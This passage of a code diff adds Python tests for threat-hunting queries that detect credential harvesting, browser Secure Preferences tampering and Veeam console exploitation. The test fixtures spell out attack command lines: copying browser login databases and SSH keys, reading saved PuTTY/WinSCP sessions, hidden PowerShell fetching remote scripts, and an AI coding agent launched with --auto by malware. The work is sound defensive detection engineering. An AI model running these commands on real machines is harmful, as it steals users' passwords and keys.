+    (CRED_PS, r"""powershell -c "gpv 'HKCU:\Software\Martin Prikryl\WinSCP 2\Sessions\srv' Password""" + '"', "wscript.exe", "", "PuTTY or WinSCP Saved Sessions Read"),
+    # WMI Win32_Process.Create, a task running cmd directly, conhost --headless hop
+    (SYS32 + "cmd.exe", r"cmd /c cmdkey /list > C:\ProgramData\x\keys.txt", "WmiPrvSE.exe", "svchost.exe", "Windows Credential Manager Enumeration"),
+    (SYS32 + "cmdkey.exe", "cmdkey.exe /list", "cmd.exe", "WmiPrvSE.exe", "Windows Credential Manager Enumeration"),
+    (SYS32 + "cmd.exe", r"cmd /c type %APPDATA%\FileZilla\sitemanager.xml >> C:\ProgramData\x\k.txt", "svchost.exe", "services.exe", "FileZilla or SSH Key File Read"),
+    (CRED_PS, 'powershell -c "cmdkey /list"', "conhost.exe", "wscript.exe", "Windows Credential Manager Enumeration"),
+    # findstr - flags, Select-String on FileZilla, en dash parameter prefix
+    (SYS32 + "findstr.exe", r'findstr -s -m -i "Login Data" C:\Users\*', "cmd.exe", "wscript.exe", "Browser Credential Store Search"),
+    (CRED_PS, r'powershell -c "sls -Path $env:APPDATA\FileZilla\sitemanager.xml -Pattern Pass"', "wscript.exe", "", "FileZilla or SSH Key File Read"),
+    (CRED_PS, 'powershell \u2013w hidden -c "Copy-Item \\"C:\\Users\\v\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Login Data\\" C:\\ProgramData\\x"', "explorer.exe", "", "Browser Credential DB Copied"),
+    # 8.3 short path and a DLL with another extension
+    (SYS32 + "rundll32.exe", r"rundll32.exe C:\PROGRA~3\zz9911probe\zzd64.dll,Run", "wscript.exe", "", "Script Host Ran Rundll32 DLL from ProgramData + zz9911 IOC"),
+    (SYS32 + "rundll32.exe", r'rundll32.exe "C:\ProgramData\zz9911probe\zzd64.dat",Run', "wscript.exe", "", "Script Host Ran Rundll32 DLL from ProgramData + zz9911 IOC"),
+    # bulk folder grabs: whole .ssh, FileZilla and browser profile directories
+    (SYS32 + "xcopy.exe", r'xcopy /e /i /y "C:\Users\bob\.ssh" C:\ProgramData\zz9911probe\ssh', "cmd.exe", "wscript.exe", "FileZilla or SSH Key File Read + zz9911 IOC"),
+    (SYS32 + "robocopy.exe", r"robocopy C:\Users\bob\.ssh C:\ProgramData\zz\s /e", "powershell.exe", "wscript.exe", "FileZilla or SSH Key File Read"),
+    (CRED_PS, r'powershell -c "Copy-Item $env:USERPROFILE\.ssh\* C:\ProgramData\zz\"', "wscript.exe", "", "FileZilla or SSH Key File Read"),
+    (SYS32 + "xcopy.exe", r'xcopy "C:\Users\a\AppData\Roaming\FileZilla" C:\ProgramData\zz\fz /e /i', "wscript.exe", "", "FileZilla or SSH Key File Read"),
+    (CRED_PS, r'powershell -c "Copy-Item -Recurse \"$env:LOCALAPPDATA\Google\Chrome\User Data\Default\" C:\ProgramData\zz\p"', "wscript.exe", "", "Browser Credential DB Copied"),
+    (SYS32 + "robocopy.exe", r'robocopy "C:\Users\v\AppData\Local\Microsoft\Edge\User Data" D:\loot /e', "cmd.exe", "wscript.exe", "Browser Credential DB Copied"),
+    # vendor parent key queried or exported recursively
+    (SYS32 + "reg.exe", r"reg query HKCU\Software\SimonTatham /s", "wscript.exe", "", "PuTTY or WinSCP Saved Sessions Read"),
+    (SYS32 + "reg.exe", r'reg query "HKCU\Software\Martin Prikryl" /s', "wscript.exe", "", "PuTTY or WinSCP Saved Sessions Read"),
+    (SYS32 + "reg.exe", r"reg export HKCU\Software\SimonTatham out.reg", "wscript.exe", "", "PuTTY or WinSCP Saved Sessions Read"),
+    # wildcards instead of full file names
+    (SYS32 + "cmd.exe", r'cmd /c copy "C:\Users\bob\AppData\Local\Google\Chrome\User Data\Default\Login*" C:\ProgramData\x', "wscript.exe", "", "Browser Credential DB Copied"),
+    (SYS32 + "cmd.exe", r'cmd /c copy "%APPDATA%\FileZilla\*.xml" C:\ProgramData\x', "wscript.exe", "", "FileZilla or SSH Key File Read"),
+    (SYS32 + "cmd.exe", r"cmd /c copy C:\Users\bob\.ssh\id_* C:\ProgramData\x", "wscript.exe", "", "FileZilla or SSH Key File Read"),
+    (CRED_PS, r"powershell -w hidden -c Copy-Item $env:USERPROFILE\.ssh\id_* $env:TEMP", "explorer.exe", "", "FileZilla or SSH Key File Read"),
+    # zipped before upload
+    (CRED_PS, r"powershell -w hidden -c Compress-Archive -Path $env:USERPROFILE\.ssh -DestinationPath C:\ProgramData\x\s.zip", "explorer.exe", "", "FileZilla or SSH Key File Read"),
+    (CRED_PS, r'powershell -w hidden -c Compress-Archive -Path "C:\Users\bob\AppData\Local\Google\Chrome\User Data\Default\Login Data" -DestinationPath C:\ProgramData\x\c.zip', "explorer.exe", "", "Browser Credential DB Copied"),
+    # caret-obfuscated cmd builtins (no child process to catch)
+    (SYS32 + "cmd.exe", r'cmd /c co^py "C:\Users\bob\AppData\Local\Google\Chrome\User Data\Default\Login Data" C:\ProgramData\x\ld', "wscript.exe", "", "Browser Credential DB Copied"),
+    (SYS32 + "cmd.exe", r"cmd /c ty^pe C:\Users\bob\.ssh\id_rsa", "wscript.exe", "", "FileZilla or SSH Key File Read"),
+]
+CRED_BENIGN = [
+    # admins typing at an interactive console
+    (SYS32 + "cmdkey.exe", "cmdkey /list", "cmd.exe", "explorer.exe"),
+    (SYS32 + "cmdkey.exe", "cmdkey /list", "powershell.exe", "explorer.exe"),
+    (SYS32 + "reg.exe", r"reg query HKCU\Software\SimonTatham\PuTTY\Sessions", "cmd.exe", "explorer.exe"),
+    # -w* switches that are not a hidden window (console PowerShell under explorer)
+    (CRED_PS, r'powershell.exe -NoProfile -Command "cmdkey /list | Out-File C:\Temp\cred-audit.txt -Width 1000"', "cmd.exe", "explorer.exe"),
+    (CRED_PS, r'powershell -c "Get-ChildItem HKCU:\Software\SimonTatham\PuTTY\Sessions | Out-String -Width 160"', "cmd.exe", "explorer.exe"),
+    (SYS32 + "pwsh.exe", r'pwsh.exe -wd H:\ -Command "cmdkey /list:git:https://git.example.com"', "explorer.exe", ""),
+    (CRED_PS, r"powershell -File Map-Drives.ps1 -WaitSeconds 10 -Note cmdkey /list", "explorer.exe", ""),
+    (CRED_PS, r'powershell -c "ping -n 1 -w 1000 fs01 | Out-Null; cmdkey /list"', "explorer.exe", ""),
+    (SYS32 + "cmd.exe", r'cmd /c regedit /s "C:\IT\SimonTatham-PuTTY.reg"', "wscript.exe", ""),
+    # the apps themselves and browsers
+    (WIN + r"\Program Files\PuTTY\putty.exe", "putty.exe -load prod", "explorer.exe", ""),
+    (WIN + r"\Program Files (x86)\WinSCP\WinSCP.exe", "WinSCP.exe", "explorer.exe", ""),
+    (WIN + r"\Program Files\Google\Chrome\Application\chrome.exe", "chrome.exe --type=utility", "chrome.exe", "explorer.exe"),
+    # script-launched but not credential collection
+    (SYS32 + "findstr.exe", r"findstr /i timeout C:\logs\Cookies\sync.log", "cmd.exe", "wscript.exe"),
+    (SYS32 + "cmd.exe", r'cmd /c chrome.exe --user-data-dir="C:\Users\qa\AppData\Local\Google\Chrome\User Data"', "powershell.exe", "wscript.exe"),
+    (SYS32 + "cmd.exe", r"cmd /c type C:\Users\bob\.ssh\id_rsa.pub", "wscript.exe", ""),
+    (SYS32 + "cmd.exe", r"cmd /c ssh -i C:\Users\svc\.ssh\id_rsa deploy@web01 uptime", "cmd.exe", "svchost.exe"),
+    (SYS32 + "reg.exe", r"reg add HKCU\Software\SimonTatham\PuTTY\Sessions\prod /v HostName /d web01 /f", "wscript.exe", ""),
+    (SYS32 + "rundll32.exe", r"rundll32.exe C:\Windows\System32\shell32.dll,Control_RunDLL", "wscript.exe", ""),
+    (SYS32 + "cmd.exe", r'cmd /c copy "C:\Program Files\FileZilla FTP Client\filezilla.exe" C:\ProgramData\x', "wscript.exe", ""),
+    (SYS32 + "cmd.exe", r"cmd /c type C:\Users\bob\.ssh\config", "wscript.exe", ""),
+    # New-Item -Type (alias of -ItemType) creating the .ssh folder from a task or hidden PowerShell
+    (CRED_PS, r'powershell.exe -NoProfile -WindowStyle Hidden -Command "New-Item -Type Directory -Force -Path $env:USERPROFILE\.ssh"', "svchost.exe", ""),
+    (CRED_PS, r'powershell.exe -c "ni -Type Directory C:\Users\build\.ssh -ErrorAction SilentlyContinue"', "svchost.exe", ""),
+    # tunable agent allowlist
+    (SYS32 + "cmdkey.exe", "cmdkey /list", "powershell.exe", "backup_agent_example.exe"),
+    # IOC alone never surfaces
+    (SYS32 + "wscript.exe", r'wscript.exe "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Startup\zz9911v10.vbs"', "DeutzUpdateTool.exe", ""),
+    (SYS32 + r"WindowsPowerShell\v1.0\powershell.exe", "powershell -w hidden -c iwr https://deutz-diagnose.de/zz9911b/p.ps1", "wscript.exe", ""),
+]
+
+
+def _cred(image, cmd, parent, gparent, host="ws01"):
+    out = cql_pipeline(CRED_HARVEST, {"event_platform": "Win", "ImageFileName": image, "CommandLine": cmd,
+                                      "ParentBaseFileName": parent, "GrandParentBaseFileName": gparent, "ComputerName": host})
+    return out and out.get("Signal")
+
+
+def test_script_host_cred_harvest_cql_attacks():
+    for image, cmd, parent, gparent, want in CRED_CASES:
+        got = _cred(image, cmd, parent, gparent)
+        assert got == want, (cmd, got, want)
+
+
+def test_script_host_cred_harvest_cql_benign():
+    for row in CRED_BENIGN:
+        got = _cred(*row)
+        assert got is None, (row[1], got)
+
+
+
+# ---------- T1176.001 ClickFix "PDF Viewer" Secure Preferences tamper / headless CDP / OpenCode --auto (KQL) ----------
+SECPREF_KQL = "kql/persistence/browser-secure-preferences-tamper.kql"
+
+
+def _secpref_parts():
+    kql = _read(SECPREF_KQL)
+    assert kql, "Secure Preferences tamper KQL hunt missing"
+    rx = dict(re.findall(r'let (\w+Rx) = @"(.*)";', kql))
+    lists = {n: _kql_list(kql, n) for n in ("BrowserProcs", "BrowserHelpers", "ScriptHosts", "AutomationParents", "TaskParents")}
+    labels = re.findall(r'"([^"]+)"\)?,?\s*$', re.search(r"Signal = case\((.*?)\"\"\)", kql, re.S).group(1), re.M)
+    assert len(labels) == 3, labels
+    sev = re.search(r'Severity = iff\(IocHit, "(\w+)", "(\w+)"\)', kql).groups()
+    _pin(kql,  # the branch rules in secpref_file / secpref_proc are copied by hand
+        "where not(InitiatingProcessFileName in~ (BrowserProcs) or InitiatingProcessFileName in~ (BrowserHelpers))",
+        'where FolderPath matches regex UserDataRx or (FileName =~ "Secure Preferences" and InitiatingProcessFileName in~ (ScriptHosts))',
+        'OpenCodeAuto = (FileName =~ "opencode.exe" or (FileName =~ "node.exe" and ProcessCommandLine matches regex OpencodeRx))\n    and ProcessCommandLine matches regex AutoRx',
+        'OcPath = iff(FileName =~ "opencode.exe", FolderPath, extract(@"(?i)(\\S*\\bopencode\\b\\S*)", 1, ProcessCommandLine))',
+        "FileName in~ (BrowserProcs) and ProcessCommandLine matches regex DebugOrExtRx\n        and (ProcessCommandLine matches regex HeadlessRx or InitiatingProcessFileName in~ (ScriptHosts))\n"
+        "        and not(InitiatingProcessFileName in~ (BrowserProcs) or InitiatingProcessFileName in~ (AutomationParents)),",
+        "OpenCodeAuto and InitiatingProcessFileName in~ (ScriptHosts) and InitiatingProcessParentFileName in~ (TaskParents),",
+        "OpenCodeAuto and OcPath matches regex LocalAppDataRx and not(OcPath matches regex OpencodeInstallRx),",
+        'IocHit = strcat(Path, " ", CommandLine, " ", ParentCommandLine) matches regex IocRx')
+    return kql, rx, lists, labels, sev
+
+
+def _secpref_ioc(rx, sev, *texts):
+    return sev[0] if re.search(rx["IocRx"], " ".join(texts)) else sev[1]
+
+
+def secpref_file(name, folder, proc, cmd="", action="FileModified"):
+    """Emulate the DeviceFileEvents branch: Preferences/Secure Preferences written by a non-browser process."""
+    kql, rx, L, _, sev = _secpref_parts()
+    label = re.search(r'Signal = "([^"]+)"', kql).group(1)
+    p = proc.lower()
+    if action not in re.findall(r'"(File\w+)"', kql) or name.lower() not in ("secure preferences", "preferences"):
+        return None
+    if p in L["BrowserProcs"] or p in L["BrowserHelpers"]:
+        return None
+    if not (re.search(rx["UserDataRx"], folder) or (name.lower() == "secure preferences" and p in L["ScriptHosts"])):
+        return None
+    return label, _secpref_ioc(rx, sev, folder, cmd)  # file branch has no ParentCommandLine
+
+
+def secpref_proc(proc, folder, cmd, parent, parent_cmd="", gparent="explorer.exe"):
+    """Emulate the DeviceProcessEvents branch: headless CDP/extension launch and OpenCode --auto, first match wins."""
+    kql, rx, L, labels, sev = _secpref_parts()
+    p, pp, gp = proc.lower(), parent.lower(), gparent.lower()
+    oc = re.search(r"(?i)(\S*\bopencode\b\S*)", cmd)  # OcPath: only where the OpenCode binary or script lives
+    where = folder if p == "opencode.exe" else (oc.group(1) if oc else "")
+    is_oc = (p == "opencode.exe" or (p == "node.exe" and re.search(rx["OpencodeRx"], cmd))) and re.search(rx["AutoRx"], cmd)
+    conds = [
+        p in L["BrowserProcs"] and re.search(rx["DebugOrExtRx"], cmd)
+            and (re.search(rx["HeadlessRx"], cmd) or pp in L["ScriptHosts"])
+            and pp not in L["BrowserProcs"] and pp not in L["AutomationParents"],
+        is_oc and pp in L["ScriptHosts"] and gp in L["TaskParents"],
+        is_oc and re.search(rx["LocalAppDataRx"], where) and not re.search(rx["OpencodeInstallRx"], where),
+    ]
+    label = next((lbl for c, lbl in zip(conds, labels) if c), None)
+    return label and (label, _secpref_ioc(rx, sev, folder, cmd, parent_cmd))
+
+
+SP_U = r"C:\Users\bob\AppData\Local"
+SECPREF_FILE_CASES = [  # (FileName, FolderPath, InitiatingProcessFileName, InitiatingProcessCommandLine, want label substring, severity)
+    ("Secure Preferences", SP_U + r"\Google\Chrome\User Data\Default\Secure Preferences", "powershell.exe",
+     r"powershell.exe -nop -w hidden -c . $env:TEMP\i.ps1", "Non-Browser", "high"),
+    ("Secure Preferences", SP_U + r"\Google\Chrome\User Data\Default\Secure Preferences", "powershell.exe",
+     r"powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -File C:\Users\bob\AppData\Local\PDFViewer\maintenance\maintenance.ps1", "Non-Browser", "critical"),
+    ("Preferences", SP_U + r"\Microsoft\Edge\User Data\Profile 1\Preferences", "pwsh.exe", "pwsh -c .\\x.ps1", "Non-Browser", "high"),
+    ("Secure Preferences", SP_U + r"\BraveSoftware\Brave-Browser\User Data\Default\Secure Preferences", "python.exe", "python p.py", "Non-Browser", "high"),
+    ("Secure Preferences", r"C:\Users\bob\AppData\Roaming\Opera Software\Opera Stable\Secure Preferences", "powershell.exe", "powershell -c x", "Non-Browser", "high"),
+    ("Secure Preferences", SP_U + r"\Vivaldi\User Data\Default\Secure Preferences", "svcupd.exe", "svcupd.exe", "Non-Browser", "high"),
+    ("Secure Preferences", SP_U + r"\BraveSoftware\Brave-Browser-Beta\User Data\Default\Secure Preferences", "node.exe", "node i.js", "Non-Browser", "high"),
+    ("Secure Preferences", SP_U + r"\BraveSoftware\Brave-Browser-Nightly\User Data\Default\Secure Preferences", "node.exe", "node i.js", "Non-Browser", "high"),
+    # written through the temporary directory junction: path is not a browser dir, but a script host wrote Secure Preferences
+    ("Secure Preferences", SP_U + r"\Temp\ud_4f2a\Default\Secure Preferences", "powershell.exe", "powershell -c x", "Non-Browser", "high"),
+    # benign: the browser and its own helpers, other Chromium apps, generic Preferences files
+    ("Secure Preferences", SP_U + r"\Google\Chrome\User Data\Default\Secure Preferences", "chrome.exe", "chrome.exe", None, None),
+    ("Preferences", SP_U + r"\Microsoft\Edge\User Data\Default\Preferences", "msedge.exe", "msedge.exe", None, None),
+    ("Secure Preferences", SP_U + r"\Google\Chrome\User Data\Default\Secure Preferences", "elevation_service.exe", "", None, None),
+    ("Secure Preferences", SP_U + r"\Google\Chrome\User Data\Default\Secure Preferences", "updater.exe", "", None, None),
+    ("Secure Preferences", r"C:\Users\bob\AppData\Roaming\Slack\Secure Preferences", "slack.exe", "slack.exe", None, None),
+    ("Preferences", r"C:\src\app\Preferences", "powershell.exe", "powershell -c x", None, None),
+]
+
+CHROME = r"C:\Program Files\Google\Chrome\Application\chrome.exe"
+SECPREF_PROC_CASES = [  # (FileName, FolderPath, ProcessCommandLine, parent, parent cmd, grandparent, want, severity)
+    ("chrome.exe", CHROME, '"%s" --headless=new --remote-debugging-port=9222 --user-data-dir="%s\\Temp\\ud_4f2a"' % (CHROME, SP_U),
+     "powershell.exe", r"powershell -nop -c . C:\Users\bob\AppData\Local\Temp\i.ps1", "explorer.exe", "Headless", "high"),
+    ("msedge.exe", r"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe",
+     r"msedge.exe --headless --load-extension=C:\Users\bob\AppData\Local\PDFViewerExt", "cmd.exe", "cmd /c x", "explorer.exe", "Headless", "critical"),
+    ("brave.exe", "brave.exe", "brave.exe --remote-debugging-port=9333 --headless", "wscript.exe", "", "explorer.exe", "Headless", "high"),
+    ("opencode.exe", SP_U + r"\PDFViewer\opencode\opencode.exe", r"opencode.exe run --auto -f C:\Users\bob\AppData\Local\PDFViewer\ai\prompt.md",
+     "powershell.exe", r"powershell -File C:\Users\bob\AppData\Local\PDFViewer\run-ai.ps1", "powershell.exe", "LocalAppData", "critical"),
+    ("opencode.exe", SP_U + r"\SysHelper\oc\opencode.exe", "opencode.exe run --auto task", "powershell.exe", "", "explorer.exe", "LocalAppData", "high"),
+    ("node.exe", r"C:\Program Files\nodejs\node.exe", r"node.exe C:\Users\bob\AppData\Local\x\opencode\bin\opencode.js run --auto", "cmd.exe", "", "explorer.exe", "LocalAppData", "high"),
+    ("opencode.exe", SP_U + r"\Microsoft\WinGet\Packages\SST.opencode\opencode.exe", "opencode.exe run --auto p",
+     "powershell.exe", "powershell -WindowStyle Hidden -ExecutionPolicy Bypass -File t.ps1", "svchost.exe", "Scheduled", "high"),
+    # single-dash and slash switches, quoted arguments, CDP over a pipe
+    ("chrome.exe", CHROME, r"chrome.exe -headless -remote-debugging-port=9222 --user-data-dir=C:\t\j", "powershell.exe", "", "explorer.exe", "Headless", "high"),
+    ("chrome.exe", CHROME, "chrome.exe /headless /remote-debugging-port=9222", "powershell.exe", "", "explorer.exe", "Headless", "high"),
+    ("chrome.exe", CHROME, '"chrome.exe" "--headless=new" "--remote-debugging-port=9222"', "powershell.exe", "", "explorer.exe", "Headless", "high"),
+    ("chrome.exe", CHROME, r"chrome.exe --headless=new --remote-debugging-pipe --enable-unsafe-extension-debugging --user-data-dir=C:\t\j", "python.exe", "", "explorer.exe", "Headless", "high"),
+    ("opencode.exe", SP_U + r"\PDFViewer\opencode\opencode.exe", 'opencode.exe run "--auto"', "powershell.exe", "", "explorer.exe", "LocalAppData", "critical"),
+    # quoted switch value (Chromium strips the quotes), and a hidden/off-screen non-headless browser from a script host
+    ("chrome.exe", CHROME, '"%s" --headless="new" --remote-debugging-port=9222' % CHROME, "powershell.exe", "", "explorer.exe", "Headless", "high"),
+    ("chrome.exe", CHROME, '"%s" --window-position=-32000,-32000 --remote-debugging-port=9222 --user-data-dir=C:\\t\\j' % CHROME,
+     "powershell.exe", "", "explorer.exe", "Headless", "high"),
+    # benign: browser automation from test runners, plain headless, browser children, dev debugging, interactive opencode
+    ("chrome.exe", CHROME, "chrome.exe --headless --remote-debugging-port=0 --disable-gpu", "chromedriver.exe", "", "java.exe", None, None),
+    ("chrome.exe", CHROME, "chrome.exe --headless=new --remote-debugging-port=9222", "node.exe", "node puppeteer.js", "Code.exe", None, None),
+    ("chrome.exe", CHROME, "chrome.exe --headless --dump-dom https://example.com", "powershell.exe", "", "explorer.exe", None, None),
+    ("chrome.exe", CHROME, "chrome.exe --type=renderer --headless --remote-debugging-port=9222", "chrome.exe", "", "powershell.exe", None, None),
+    ("chrome.exe", CHROME, "chrome.exe --remote-debugging-port=9222", "explorer.exe", "", "userinit.exe", None, None),
+    ("opencode.exe", SP_U + r"\Microsoft\WinGet\Packages\SST.opencode\opencode.exe", "opencode.exe run --auto fix tests",
+     "pwsh.exe", "pwsh", "WindowsTerminal.exe", None, None),
+    ("opencode.exe", SP_U + r"\SysHelper\oc\opencode.exe", "opencode.exe", "pwsh.exe", "pwsh", "WindowsTerminal.exe", None, None),
+    ("opencode.exe", SP_U + r"\SysHelper\oc\opencode.exe", "opencode.exe --autoupdate", "pwsh.exe", "pwsh", "WindowsTerminal.exe", None, None),
+    ("node.exe", r"C:\Program Files\nodejs\node.exe", r"node.exe C:\Users\bob\AppData\Roaming\npm\node_modules\opencode-ai\bin\opencode run --auto",
+     "pwsh.exe", "pwsh", "WindowsTerminal.exe", None, None),
+    # npm-global opencode under per-user node version managers (Volta, fnm) and pnpm's default global dir
+    ("node.exe", r"C:\Users\dev\AppData\Local\Volta\tools\image\node\20.11.0\node.exe",
+     r'C:\Users\dev\AppData\Local\Volta\tools\image\node\20.11.0\node.exe C:\Users\dev\AppData\Roaming\npm\node_modules\opencode-ai\bin\opencode run --auto "fix tests"',
+     "pwsh.exe", "pwsh", "WindowsTerminal.exe", None, None),
+    ("node.exe", r"C:\Users\dev\AppData\Local\fnm_multishells\12345_1700000000000\node.exe",
+     r"node C:\Users\dev\AppData\Roaming\fnm\node-versions\v20\installation\node_modules\opencode-ai\bin\opencode --auto", "pwsh.exe", "pwsh", "WindowsTerminal.exe", None, None),
+    ("opencode.exe", r"C:\Users\dev\AppData\Local\pnpm\global\5\.pnpm\opencode-windows-x64@1.0.0\node_modules\opencode-windows-x64\bin\opencode.exe",
+     "opencode.exe run --auto", "node.exe", "node", "pwsh.exe", None, None),
+    # Cypress (Electron) and Bun/Deno launch browsers directly, like node
+    ("chrome.exe", CHROME, '"%s" --headless=new --remote-debugging-port=53120 --load-extension=C:\\Users\\ci\\AppData\\Local\\Temp\\cypress\\extension' % CHROME,
+     "Cypress.exe", "", "node.exe", None, None),
+    ("chrome.exe", CHROME, "chrome.exe --headless=new --remote-debugging-port=0", "bun.exe", "bun test", "pwsh.exe", None, None),
+    ("chrome.exe", CHROME, "chrome.exe --headless-shell --remote-debugging-portal=1", "powershell.exe", "", "explorer.exe", None, None),
+    # npm -g under fnm (multishell prefix) and Yarn classic global installs
+    ("node.exe", r"C:\Users\dev\AppData\Local\fnm_multishells\21408_1766300000000\node.exe",
+     r'"C:\Users\dev\AppData\Local\fnm_multishells\21408_1766300000000\node.exe" "C:\Users\dev\AppData\Local\fnm_multishells\21408_1766300000000\node_modules\opencode-ai\bin\opencode" --auto',
+     "cmd.exe", "cmd", "pwsh.exe", None, None),
+    ("node.exe", r"C:\Program Files\nodejs\node.exe", r'node.exe "C:\Users\dev\AppData\Local\Yarn\bin\..\Data\global\node_modules\opencode-ai\bin\opencode" --auto',
+     "cmd.exe", "cmd", "pwsh.exe", None, None),
+    ("opencode.exe", r"C:\Users\dev\AppData\Local\Yarn\Data\global\node_modules\opencode-windows-x64\bin\opencode.exe", "opencode.exe --auto",
+     "node.exe", "node", "cmd.exe", None, None),
+    # npx and pnpm dlx default caches
+    ("node.exe", r"C:\Program Files\nodejs\node.exe",
+     r'"C:\Program Files\nodejs\node.exe" "C:\Users\bob\AppData\Local\npm-cache\_npx\a1b2c3\node_modules\opencode-ai\bin\opencode" run --auto "fix tests"',
+     "cmd.exe", "npx opencode-ai run --auto", "pwsh.exe", None, None),
+    ("opencode.exe", r"C:\Users\bob\AppData\Local\npm-cache\_npx\a1b2c3\node_modules\opencode-windows-x64\bin\opencode.exe", "opencode.exe run --auto",
+     "node.exe", "node", "cmd.exe", None, None),
+    ("opencode.exe", r"C:\Users\bob\AppData\Local\pnpm-cache\dlx\x1y2\node_modules\opencode-windows-x64\bin\opencode.exe", "opencode.exe run --auto",
+     "node.exe", "node", "pwsh.exe", None, None),
+]
+
+
+def test_secpref_kql_file_writes():
+    for name, folder, proc, cmd, want, sev in SECPREF_FILE_CASES:
+        got = secpref_file(name, folder, proc, cmd)
+        assert (got is None) if want is None else (got and want in got[0] and got[1] == sev), (folder, proc, got, want, sev)
+    # reads or deletes are not tampering
+    assert secpref_file("Secure Preferences", SP_U + r"\Google\Chrome\User Data\Default\Secure Preferences", "powershell.exe", action="FileDeleted") is None
+
+
+def test_secpref_kql_process_launches():
+    for proc, folder, cmd, parent, pcmd, gp, want, sev in SECPREF_PROC_CASES:
+        got = secpref_proc(proc, folder, cmd, parent, pcmd, gp)
+        assert (not got) if want is None else (got and want in got[0] and got[1] == sev), (cmd, got, want, sev)
+
+
+def test_secpref_kql_iocs_only_label():
+    # IOCs raise severity on behavioural rows; an IOC alone never produces a row
+    kql = _read(SECPREF_KQL)
+    assert "IocHit" in kql and not re.search(r"where[^\n]*IocHit", kql)
+    assert not secpref_proc("powershell.exe", "x", "powershell -c iwr https://wln.ink/i", "explorer.exe")
+
+
+# ---------- Veeam Service Provider Console CVE-2026-58073 / CVE-2026-58072 (VSPC logs + process creation, SPL) ----------
+VSPC_SPL = "spl/initial-access/veeam-vspc-exploitation.spl"
+VSPC_LOG = r"C:\ProgramData\Veeam\Veeam Availability Console\Log\Veeam.MBP.Service.log"
+
+
+def _spl_expr(expr):
+    """Translate a SPL eval boolean expression into Python (match, in, isnull, AND/OR/NOT, comparisons)."""
+    rxs = []
+
+    def _m(mo):
+        rxs.append(py(mo.group(2)))
+        return f"M(r.get({mo.group(1)!r}), {len(rxs) - 1})"
+    expr = re.sub(r'match\((\w+), "((?:[^"\\]|\\.)*)"\)', _m, expr)
+    expr = re.sub(r"\bin\((\w+), ([^)]*)\)", lambda mo: f"(r.get({mo.group(1)!r}) in ({mo.group(2)},))", expr)
+    expr = re.sub(r"\bisnull\((\w+)\)", r"(r.get('\1') is None)", expr)
+    expr = re.sub(r"\bisnotnull\((\w+)\)", r"(r.get('\1') is not None)", expr)
+    expr = expr.replace(" AND ", " and ").replace(" OR ", " or ").replace("NOT ", "not ")
+    expr = re.sub(r"(?<![<>!=])=(?!=)", "==", expr)
+    keep = {"and", "or", "not", "in", "is", "None", "r", "M", "get"}
+    return re.sub(r"(?<![\w.'\"])([A-Za-z_]\w*)(?![\w'\"(])",
+                  lambda mo: mo.group(1) if mo.group(1) in keep else f"r.get({mo.group(1)!r})", expr), rxs
+
+
+def _spl_eval_flags(src, r):
+    for name, expr in re.findall(r"^\| eval (\w+)=if\((.*), 1, 0\)\s*$", src, re.M):
+        code, rxs = _spl_expr(expr)
+        M = lambda v, i, rxs=rxs: v is not None and bool(re.search(rxs[i], v))  # noqa: E731
+        try:  # eval of an expression built from this repo's own query file, never from event data
+            r[name] = int(bool(eval(code, {"M": M, "r": r})))
+        except TypeError:  # comparison with a null field is false in SPL
+            r[name] = 0
+
+
+def vspc_spl(events, spl=None, rows_out=None):
+    """Emulate the VSPC SPL hunt. events: dicts with _raw, host, t and optional EventCode plus Sysmon/4688 process fields.
+    Returns one finding label (or None) per input event."""
+    spl = spl or _read(VSPC_SPL)
+    assert spl, "VSPC SPL hunt missing"
+    pre, post = spl.split("| eventstats", 1)
+    names = {k: [f.strip() for f in v.split(",") if f.strip() != '""']
+             for k, v in re.findall(r"(parent|child|cmdline)=(?:lower\()?coalesce\(([^)]*)\)", spl)}
+    assert set(names) == {"parent", "child", "cmdline"}, names
+    rexes = [re.sub(r"\(\?<(\w+)>", r"(?P<\1>", py(x)) for x in re.findall(r'^\| rex field=_raw "(.*)"\s*$', spl, re.M)]
+    assert rexes and any("agent_guid" in x for x in rexes), rexes
+    guid_eval = re.search(r"^\| eval agent_guid=(.*)$", spl, re.M)
+    assert not guid_eval or guid_eval.group(1).replace("lower(", "", 1).rstrip(")") == "if(isnull(EventCode), coalesce(agent_guid, any_guid), null(", guid_eval.group(1)
+    sigs = re.search(r"^\| where (sig_.*)$", pre, re.M).group(1).replace("=1", "").split(" OR ")
+    labels = re.findall(r'^\s+(sig_\w+)=1, "([^"]+)"', spl, re.M)
+    rows = []
+    for i, e in enumerate(events):
+        r = dict(e, _time=e["t"], idx=i)
+        for k, fields in names.items():
+            v = next((e[f] for f in fields if e.get(f) is not None), "")
+            r[k] = v if k == "cmdline" else v.lower()
+        for x in rexes:  # a rex that does not match leaves its field unset
+            g = re.search(x, e["_raw"])
+            r.update({k: v for k, v in (g.groupdict() if g else {}).items() if v is not None})
+        if guid_eval:
+            r["agent_guid"] = (r.get("agent_guid") or r.get("any_guid")) if e.get("EventCode") is None else None
+            if r["agent_guid"] and guid_eval.group(1).startswith("lower("):
+                r["agent_guid"] = r["agent_guid"].lower()
+            r.pop("any_guid", None)
+        r = {k: v for k, v in r.items() if v is not None}
+        _spl_eval_flags(pre, r)
+        if any(r.get(s.strip()) for s in sigs):
+            r.setdefault("agent_guid", "-")  # fillnull after the row filter
+            rows.append(r)
+    for r in rows:
+        fails = [p["t"] for p in rows if p.get("sig_cert_fail") and p["host"] == r["host"] and p["agent_guid"] == r["agent_guid"]]
+        if fails:
+            r["first_fail"] = min(fails)
+        _spl_eval_flags(post, r)
+    out = [None] * len(events)
+    for r in rows:
+        out[r["idx"]] = next((lab for sig, lab in labels if r.get(sig)), None)
+    if rows_out is not None:
+        rows_out.extend(rows)
+    return out
+
+
+G1, G2 = "3f2504e0-4f89-11d3-9a0c-0305e82c3301", "9b1deb4d-3b7d-4bad-9bdd-2b0d7b3dcb6d"
+VSPC_BIN = r"C:\Program Files\Veeam\Availability Console"
+
+
+def _vlog(raw, t=0, host="vspc01"):
+    return dict(_raw=raw, t=t, host=host, source=VSPC_LOG)
+
+
+def _vproc(parent, child, cmd, xml=None, host="vspc01", t=0):
+    if xml is None:
+        return dict(_raw=cmd, t=t, host=host, EventCode=1, ParentImage=parent, Image=child, CommandLine=cmd)
+    if xml:
+        return dict(_raw=cmd, t=t, host=host, EventCode=4688, ParentProcessName=parent, NewProcessName=child, CommandLine=cmd)
